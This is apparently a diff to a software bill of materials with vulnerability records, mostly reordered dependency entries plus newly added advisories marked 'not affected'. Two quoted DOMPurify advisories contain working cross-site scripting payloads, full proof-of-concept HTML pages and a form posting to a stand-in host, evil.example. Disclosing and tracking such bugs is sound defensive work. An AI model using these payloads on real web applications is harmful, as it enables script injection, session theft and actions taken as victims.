+          "content": "ef6ee27d7bd5fff4950c6737b68263ed63dd088f8ed5f04245be49a5f6a06590"
+        },
+        {
+          "alg": "SHA-384",
+          "content": "8cc8d00ef7cd5b76d191bfc408d0d03ce60c9346ff5a119cab605568e792cb9fc2fc8d24fec0fccd67f0b1c5377bcc07"
+        },
+        {
+          "alg": "SHA-512",
+          "content": "77b020063365eb4df1c9fd6628031d5de7261288921b016302736deffbe5f0427af8c22dfeb5e3efd3f792c1790bba1c38e61dc8be43ccaff3051f010cdb8327"
+        },
+        {
+          "alg": "SHA3-256",
+          "content": "2a25e8760f087f0e1bcd8dccaa9992174a6b98325ffed282dfa68395d2eac41d"
+        },
+        {
+          "alg": "SHA3-512",
+          "content": "55f0873589b3893f25f3cfdfdc61e2f83db1249ef615a62b4a1e69c2b86f18657a1f50929f39016d24293f1f1caba204d0864b1ee285e01fce4192becddf3fdb"
+        },
+        {
+          "alg": "SHA3-384",
+          "content": "21462cad6440441043ed928be70876ed7f42d6f8d1087acec746b31e7a8c6b9c5c5505b58e27107ce9228798feb33b21"
+        }
+      ],
+      "cpe": "cpe:2.3:a:apache:xmlschema:2.3.2:*:*:*:*:*:*:*",
+      "purl": "pkg:maven/org.apache.ws.xmlschema/xmlschema-core@2.3.2?type=bundle"
+    },
+    {
+      "type": "library",
       "bom-ref": "ccdd1d20-9f3f-4030-96ae-c54e60a0eb60",
       "group": "org.apache.ws.xmlschema",
       "name": "xmlschema-core",
@@ -4804,50 +4848,6 @@
           "url": "https://gitbox.apache.org/repos/asf?p=ws-xmlschema.git;a=summary/xmlschema-core"
         }
       ]
-    },
-    {
-      "type": "library",
-      "bom-ref": "a16e516b-e128-4075-86b9-2e631068a659",
-      "group": "org.apache.ws.xmlschema",
-      "name": "xmlschema-core",
-      "version": "2.3.2",
-      "scope": "required",
-      "hashes": [
-        {
-          "alg": "MD5",
-          "content": "67a17743abad9de9b18ee4b491ac976e"
-        },
-        {
-          "alg": "SHA-1",
-          "content": "34aaf48b18ae47015001237e93b5f3f05f1ece55"
-        },
-        {
-          "alg": "SHA-256",
-          "content": "ef6ee27d7bd5fff4950c6737b68263ed63dd088f8ed5f04245be49a5f6a06590"
-        },
-        {
-          "alg": "SHA-384",
-          "content": "8cc8d00ef7cd5b76d191bfc408d0d03ce60c9346ff5a119cab605568e792cb9fc2fc8d24fec0fccd67f0b1c5377bcc07"
-        },
-        {
-          "alg": "SHA-512",
-          "content": "77b020063365eb4df1c9fd6628031d5de7261288921b016302736deffbe5f0427af8c22dfeb5e3efd3f792c1790bba1c38e61dc8be43ccaff3051f010cdb8327"
-        },
-        {
-          "alg": "SHA3-256",
-          "content": "2a25e8760f087f0e1bcd8dccaa9992174a6b98325ffed282dfa68395d2eac41d"
-        },
-        {
-          "alg": "SHA3-512",
-          "content": "55f0873589b3893f25f3cfdfdc61e2f83db1249ef615a62b4a1e69c2b86f18657a1f50929f39016d24293f1f1caba204d0864b1ee285e01fce4192becddf3fdb"
-        },
-        {
-          "alg": "SHA3-384",
-          "content": "21462cad6440441043ed928be70876ed7f42d6f8d1087acec746b31e7a8c6b9c5c5505b58e27107ce9228798feb33b21"
-        }
-      ],
-      "cpe": "cpe:2.3:a:apache:xmlschema:2.3.2:*:*:*:*:*:*:*",
-      "purl": "pkg:maven/org.apache.ws.xmlschema/xmlschema-core@2.3.2?type=bundle"
     }
   ],
   "dependencies": [
@@ -4862,11 +4862,11 @@
       "dependsOn": []
     },
     {
-      "ref": "aeef991a-dbb3-4c8d-9164-3262d50fce71",
+      "ref": "488244f6-82a2-4c5b-89c1-979ed3b4b892",
       "dependsOn": []
     },
     {
-      "ref": "488244f6-82a2-4c5b-89c1-979ed3b4b892",
+      "ref": "aeef991a-dbb3-4c8d-9164-3262d50fce71",
       "dependsOn": []
     },
     {
@@ -4912,11 +4912,11 @@
       ]
     },
     {
-      "ref": "aa2f5275-c707-456c-9e5f-798bff2dd317",
+      "ref": "806d32b7-78c0-4fe6-a2e8-fa55eb0afcb6",
       "dependsOn": []
     },
     {
-      "ref": "806d32b7-78c0-4fe6-a2e8-fa55eb0afcb6",
+      "ref": "aa2f5275-c707-456c-9e5f-798bff2dd317",
       "dependsOn": []
     },
     {
@@ -4958,11 +4958,11 @@
       ]
     },
     {
-      "ref": "aa08864e-2e08-44d7-9fb3-3e1b6c725be9",
+      "ref": "bee0b614-c821-4248-ab79-640def53d719",
       "dependsOn": []
     },
     {
-      "ref": "bee0b614-c821-4248-ab79-640def53d719",
+      "ref": "aa08864e-2e08-44d7-9fb3-3e1b6c725be9",
       "dependsOn": []
     },
     {
@@ -4992,17 +4992,17 @@
       ]
     },
     {
-      "ref": "f2f2d22f-c5ac-45d5-8a71-3473f76597ee",
-      "dependsOn": [
-        "e14022de-03f9-4242-a932-d139876cd47b",
-        "488244f6-82a2-4c5b-89c1-979ed3b4b892"
-      ]
-    },
-    {
       "ref": "28aef658-4564-4fb6-a43b-3a5de014870a",
       "dependsOn": [
         "4bab9e3a-d5f6-4239-bc55-c11a7fdf2144",
         "aeef991a-dbb3-4c8d-9164-3262d50fce71"
+      ]
+    },
+    {
+      "ref": "f2f2d22f-c5ac-45d5-8a71-3473f76597ee",
+      "dependsOn": [
+        "e14022de-03f9-4242-a932-d139876cd47b",
+        "488244f6-82a2-4c5b-89c1-979ed3b4b892"
       ]
     },
     {
@@ -5016,11 +5016,11 @@
       "dependsOn": []
     },
     {
-      "ref": "cc6a99f8-bd3e-4f30-ba4d-f3814d0756bd",
+      "ref": "6b027965-5e08-4f80-9e82-fda4c6e0cd3d",
       "dependsOn": []
     },
     {
-      "ref": "6b027965-5e08-4f80-9e82-fda4c6e0cd3d",
+      "ref": "cc6a99f8-bd3e-4f30-ba4d-f3814d0756bd",
       "dependsOn": []
     },
     {
@@ -5032,11 +5032,11 @@
       "dependsOn": []
     },
     {
-      "ref": "873befad-9ddb-44e4-ae22-db4ff88ae4cd",
+      "ref": "8f28cefb-3058-4c98-972d-d99e88a523e4",
       "dependsOn": []
     },
     {
-      "ref": "8f28cefb-3058-4c98-972d-d99e88a523e4",
+      "ref": "873befad-9ddb-44e4-ae22-db4ff88ae4cd",
       "dependsOn": []
     },
     {
@@ -5059,11 +5059,11 @@
       ]
     },
     {
-      "ref": "630484af-0ae8-426f-8819-cd03b7ed232f",
+      "ref": "f1111df7-d498-48c5-8f8b-61977df23293",
       "dependsOn": []
     },
     {
-      "ref": "f1111df7-d498-48c5-8f8b-61977df23293",
+      "ref": "630484af-0ae8-426f-8819-cd03b7ed232f",
       "dependsOn": []
     },
     {
@@ -5288,11 +5288,11 @@
       "dependsOn": []
     },
     {
-      "ref": "ccdd1d20-9f3f-4030-96ae-c54e60a0eb60",
+      "ref": "a16e516b-e128-4075-86b9-2e631068a659",
       "dependsOn": []
     },
     {
-      "ref": "a16e516b-e128-4075-86b9-2e631068a659",
+      "ref": "ccdd1d20-9f3f-4030-96ae-c54e60a0eb60",
       "dependsOn": []
     }
   ],
@@ -7576,7 +7576,7 @@
       ],
       "description": "Request matchers created by EndpointRequest and PathRequest may not correctly handle paths with trailing slashes.\nThis may prevent security matching rules from having the intended effect and leave a path unintentionally unsecured.",
       "published": "2026-12-02T08:17:45Z",
-      "updated": "2026-12-02T19:26:40Z",
+      "updated": "2026-12-03T05:19:12Z",
       "analysis": {
         "state": "not_affected",
         "justification": "code_not_present",
@@ -8913,6 +8913,41 @@
         "state": "not_affected",
         "justification": "code_not_present",
         "detail": "Not applicable. Relates to features that are not present or not in use."
+      },
+      "affects": [
+        {
+          "ref": "825a550c-6d75-4dc7-b442-90f3422d425e"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-549f-4rpc-3rw9",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 6.1,
+          "severity": "medium",
+          "method": "CVSSv31",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+        }
+      ],
+      "cwes": [
+        79
+      ],
+      "description": "Spring MVC and WebFlux applications that obtain a data-binding Errors instance with HTML escaping enabled and then render field errors using the no-argument Errors.getFieldErrors() or Errors.getFieldError() accessors are vulnerable to arbitrary HTML/JavaScript code injection, potentially resulting in a reflected cross-site scripting (XSS) vulnerability.\n* Spring Framework 7.0.0 - 7.0.8\n* Spring Framework 6.2.0 - 6.2.19\n* Spring Framework 6.1.0 - 6.1.28\n* Spring Framework 6.0.0 - 6.0.30\n* Spring Framework 5.3.0 - 5.3.49\n* Spring Framework 5.2.25.RELEASE and earlier\n\n### Fixed Versions\n\nThe following versions contain fixes for CVE-2026-59281:\n\n| Spring Framework Version | Fixed Version | Availability |\n|---|---|---|\n| 7.0.0 – 7.0.8 | 7.0.9 | Open Source |\n| 6.2.0 – 6.2.19 | 6.2.20 | Enterprise Support Only |\n| 6.1.0 – 6.1.28 | 6.1.29 | Enterprise Support Only |\n| 6.0.0 – 6.0.30 | 6.0.31 | Enterprise Support Only |\n| 5.3.0 – 5.3.49 | 5.3.50 | Enterprise Support Only |\n| 5.2.25.RELEASE and earlier | 5.2.26 | Enterprise Support Only",
+      "published": "2026-08-27T21:31:39Z",
+      "updated": "2026-12-03T21:36:08Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
       },
       "affects": [
         {
@@ -20180,6 +20215,86 @@
         "state": "not_affected",
         "justification": "code_not_reachable",
         "detail": "Not applicable as this is a transitive dependency only used for internally controlled markdown rendering."
+      },
+      "affects": [
+        {
+          "ref": "00b75305-3e7c-4346-8cba-4715894e797b"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-hrxw-jjj6-2g2j",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 7.6,
+          "severity": "high",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:P/VC:H/VI:H/VA:L/SC:N/SI:N/SA:N"
+        }
+      ],
+      "cwes": [
+        79,
+        1336
+      ],
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 2872):\n\n   ```ts\n   if (\n     SAFE_FOR_TEMPLATES &&\n     regExpTest(EXPRESSIONS.TMPL_MARKER_SERIALIZED, serializedHTML)\n   ) {\n     _scrubOwnCharacterData(body);\n     serializedHTML = WHOLE_DOCUMENT ? body.outerHTML : body.innerHTML;\n   }\n   ```\n\n   with `TMPL_MARKER_SERIALIZED = /{{|}}|\\${|<%|%>|&lt;%|%&gt;/` in `src/regexp.ts`.\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nStep 1, first parse (inside DOMPurify). `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The tree has three separate text nodes, `{`, `{…}` and `}`, with an element between them. No single text node contains `{{` or `}}`, so the per-node scrub does nothing.\n\nStep 2, serialization:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string contains no `{{` or `}}` (a `<form>` tag sits between the braces), so `TMPL_MARKER_SERIALIZED` does not match and the post-serialization scrub is skipped. Even if it ran, it works on the same tree, where the fragments are separate text nodes.\n\nStep 3, second parse (in the consumer). When this string is assigned to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\nRoot cause: the guarantee is checked on DOMPurify's own tree and on the serialized string, but the output is not stable under a second parse. A nested `<form>` is a case where serialize-then-parse changes which text nodes are adjacent.\n\nSuggested direction:\n\n- After serialization, parse the output once more and run the text-node scrub on that tree, repeating until stable; or\n- under SAFE_FOR_TEMPLATES, remove a `<form>` nested inside another `<form>`, since it cannot survive a reparse; or\n- treat a lone `{` / `}` at a text-node boundary as unsafe when the neighbouring text across an element boundary starts or ends with a brace.\n\nA regression test for this shape would be worth adding; the current suite has none.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.18 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nMinimal check:\n\n```js\nconst clean = DOMPurify.sanitize(\n  \"<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\",\n  { SAFE_FOR_TEMPLATES: true }\n);\n// clean === \"<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\"\n\nconst div = document.createElement('div');\ndiv.innerHTML = clean;\n// div.textContent === \"{{constructor.constructor('alert(1)')()}}\"  (single text node)\n```\n\nEnd-to-end: save as `poc.html` and open it in a browser.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.18/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div class=\"comment\"></div></div>\n<pre id=\"log\"></pre>\n<script>\n  const log = (m) => (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) => log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n  const wrap = (expr) => `<form><div>{</form><form>{${expr}}</form>}`;\n  log('DOMPurify ' + DOMPurify.version);\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n</script>\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual, identical in all three browsers:\n\n```\nDOMPurify 3.4.18\nvue clean: <form><div>{<form>{$emit.constructor('xss(\"vue\")')()}</form>}</div></form>\nEXECUTED: vue\nng clean : <form><div>{<form>{constructor.constructor('xss(\"ng\")')()}</form>}</div></form>\nEXECUTED: ng\n```\n\nControl, same config: `<p>{{constructor.constructor('alert(1)')()}}</p>` returns `<p> </p>`.\n\nServer-side: with DOMPurify 3.4.18 on jsdom 27.0.1, the payload returns the same string, and parsing that string yields a single text node `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the page's origin for every user who views it: session theft, actions on behalf of the victim, and content manipulation.",
+      "published": "2026-12-03T23:56:52Z",
+      "updated": "2026-12-03T23:56:53Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
+      },
+      "affects": [
+        {
+          "ref": "00b75305-3e7c-4346-8cba-4715894e797b"
+        }
+      ]
+    },
+    {
+      "id": "GHSA-qm7q-q8h9-jg8q",
+      "source": {
+        "name": "GITHUB",
+        "url": "https://github.com/advisories"
+      },
+      "ratings": [
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 6.1,
+          "severity": "medium",
+          "method": "CVSSv31",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:R/S:C/C:L/I:L/A:N"
+        },
+        {
+          "source": {
+            "name": "GITHUB",
+            "url": "https://github.com/advisories"
+          },
+          "score": 5.1,
+          "severity": "medium",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:A/VC:N/VI:N/VA:N/SC:L/SI:L/SA:N"
+        }
+      ],
+      "cwes": [
+        79,
+        1336
+      ],
+      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.17 returns strings that contain no `{{` or `}}`, but which turn into a live `{{…}}` expression as soon as the string is assigned to `innerHTML`. A template engine that then compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option, and the application uses it for its documented purpose. There are two independent variants.\n\nBoth variants reproduce on Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case and the \"expression split by a removed element\" case are still correctly scrubbed, so this is a gap in the existing protection, not a missing feature.\n\n### Details\n\n`SAFE_FOR_TEMPLATES` scrubbing happens in two places, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (`src/purify.ts`, around line 2396):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. On the final serialized string (`src/purify.ts`, around line 3273):\n\n   ```ts\n   if (SAFE_FOR_TEMPLATES) {\n     serializedHTML = _stripTemplateExpressions(serializedHTML);\n   }\n   ```\n\nBoth use the expressions in `src/regexp.ts`, e.g. `MUSTACHE_EXPR = /{{[\\w\\W]*|^[\\w\\W]*}}/g`.\n\n### Variant 1: nested `<form>` collapses on reparse\n\nInput:\n\n```html\n<form><div>{</form><form>{constructor.constructor('alert(1)')()}</form>}\n```\n\nOn the first parse, `</form>` clears the parser's form element pointer while the `<div>` is still open, so the second `<form>` is accepted as a child of the `<div>`. The DOM has three separate text nodes: `{`, `{…}` and `}`. None of them contains `{{` or `}}`, so the per-node scrub does nothing.\n\nSerialized output:\n\n```html\n<form><div>{<form>{constructor.constructor('alert(1)')()}</form>}</div></form>\n```\n\nThe string has no `{{` or `}}` either (a `<form>` tag sits between the braces), so the final string scrub also passes.\n\nWhen the consumer assigns this to `innerHTML`, the HTML parser ignores the inner `<form>` start tag because a form is already open. The three text fragments become adjacent and merge into one text node:\n\n```\n{{constructor.constructor('alert(1)')()}}\n```\n\n### Variant 2: the final string scrub cuts through markup\n\nInput:\n\n```html\n<b><i>}<x></x>}{</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nAfter the disallowed `<x>` is removed, the serialized string is `<b><i>}}{</i>{…}</b>}`. The `^[\\w\\W]*}}` branch of `MUSTACHE_EXPR` then deletes everything from the start of the string through `}}`, which removes the `<b><i>` start tags but leaves their end tags.\n\nOutput:\n\n```html\n {</i>{constructor.constructor('alert(1)')()}</b>}\n```\n\nOn reparse the orphaned `</i>` and `</b>` are dropped, and the text merges into ` {{constructor.constructor('alert(1)')()}}`.\n\nThe same regex-over-markup behaviour can also cut closing tags from the end of the output (the `{{[\\w\\W]*` branch). For example `<form action=\"https://evil.example/collect\"><input name=q>{<x></x>{</form><p>after</p>` returns `<form action=\"https://evil.example/collect\"><input name=\"q\"> ` with no `</form>`.\n\n### Root cause and suggested direction\n\nThe scrub treats \"no expression in any text node\" and \"no expression in the serialized string\" as sufficient, but the guarantee users need is \"no expression in any text node after the output is parsed again\". Possible fixes:\n\n- After serialization, reparse the output and re-run the text-node scrub until the result is stable, or scrub on a reparsed copy before returning.\n- Do not run the template regexes over serialized markup; apply them only to text nodes and attribute values, so tags are never sliced.\n- Treat lone `{` / `}` at text-node boundaries as unsafe when the adjacent sibling's text starts or ends with a brace.\n\n### Proof of concept\n\nTested with DOMPurify 3.4.17 (npm `latest`), Vue 3.5.45 and AngularJS 1.8.3 on Chromium 156, Firefox 157 and WebKit 27.2.\n\nConfiguration: `{ SAFE_FOR_TEMPLATES: true }`, nothing else.\n\nSave as `poc.html` and open it in a browser. Use `poc.html?v=2` for the second variant.\n\n```html\n<!doctype html>\n<meta charset=\"utf-8\">\n<script src=\"https://unpkg.com/dompurify@3.4.17/dist/purify.js\"></script>\n<script src=\"https://unpkg.com/vue@3.5.45/dist/vue.global.prod.js\"></script>\n<script src=\"https://unpkg.com/angular@1.8.3/angular.min.js\"></script>\n<div id=\"vue-host\"><div class=\"comment\"></div></div>\n<div id=\"ng-host\"><div class=\"comment\"></div></div>\n<pre id=\"log\"></pre>\n<script>\n  const log = (m) => (document.getElementById('log').textContent += m + '\\n');\n  window.xss = (tag) => log('EXECUTED: ' + tag);\n  const cfg = { SAFE_FOR_TEMPLATES: true };\n\n  // 1 = nested form, 2 = orphaned end tags\n  const variant = new URLSearchParams(location.search).get('v') === '2' ? 2 : 1;\n  const wrap = (expr) => variant === 1\n    ? `<form><div>{</form><form>{${expr}}</form>}`\n    : `<b><i>}<x></x>}{</i>{${expr}}</b>}`;\n\n  // Vue 3 (in-DOM template)\n  const cleanVue = DOMPurify.sanitize(wrap(`$emit.constructor('xss(\"vue\")')()`), cfg);\n  log('vue clean: ' + cleanVue);\n  document.querySelector('#vue-host .comment').innerHTML = cleanVue;\n  Vue.createApp({}).mount('#vue-host');\n\n  // AngularJS 1.8.3\n  const cleanNg = DOMPurify.sanitize(wrap(`constructor.constructor('xss(\"ng\")')()`), cfg);\n  log('ng clean : ' + cleanNg);\n  document.querySelector('#ng-host .comment').innerHTML = cleanNg;\n  angular.bootstrap(document.getElementById('ng-host'), []);\n</script>\n```\n\nExpected: the sanitized strings contain no live expression and nothing executes.\n\nActual (variant 1):\n\n```\nvue clean: <form><div>{<form>{$emit.constructor('xss(\"vue\")')()}</form>}</div></form>\nEXECUTED: vue\nng clean : <form><div>{<form>{constructor.constructor('xss(\"ng\")')()}</form>}</div></form>\nEXECUTED: ng\n```\n\nActual (variant 2):\n\n```\nvue clean:  {</i>{$emit.constructor('xss(\"vue\")')()}</b>}\nEXECUTED: vue\nng clean :  {</i>{constructor.constructor('xss(\"ng\")')()}</b>}\nEXECUTED: ng\n```\n\nControls that are still scrubbed correctly with the same config:\n\n- `<p>{{constructor.constructor('alert(1)')()}}</p>` returns `<p> </p>`\n- `<div>{<foo></foo>{constructor.constructor('alert(1)')()}<foo></foo>}</div>` returns ` </div>`\n\nServer-side: with DOMPurify 3.4.17 on jsdom 27.0.1, both payloads return the same strings, and parsing those strings yields a single text node containing `{{constructor.constructor('alert(1)')()}}`.\n\n### Impact\n\nCross-site scripting through client-side template injection.\n\nAffected: applications that sanitize untrusted HTML with `SAFE_FOR_TEMPLATES: true`, place the result in the DOM through an HTML sink such as `innerHTML`, and then have a template engine compile that DOM. Verified with Vue 3 in-DOM templates and AngularJS 1.x; other mustache-style engines that compile existing DOM are likely affected in the same way.\n\nAn attacker who can submit markup (a comment, a profile field, a rich-text message) gets arbitrary JavaScript execution in the origin of the page for every user who views it, with the usual consequences: session theft, actions on behalf of the victim, and content manipulation.",
+      "published": "2026-12-03T18:07:54Z",
+      "updated": "2026-12-03T18:07:56Z",
+      "analysis": {
+        "state": "not_affected",
+        "justification": "code_not_present",
+        "detail": "Not applicable. The related feature leading to this vulnerability is not used."
       },
       "affects": [
         {
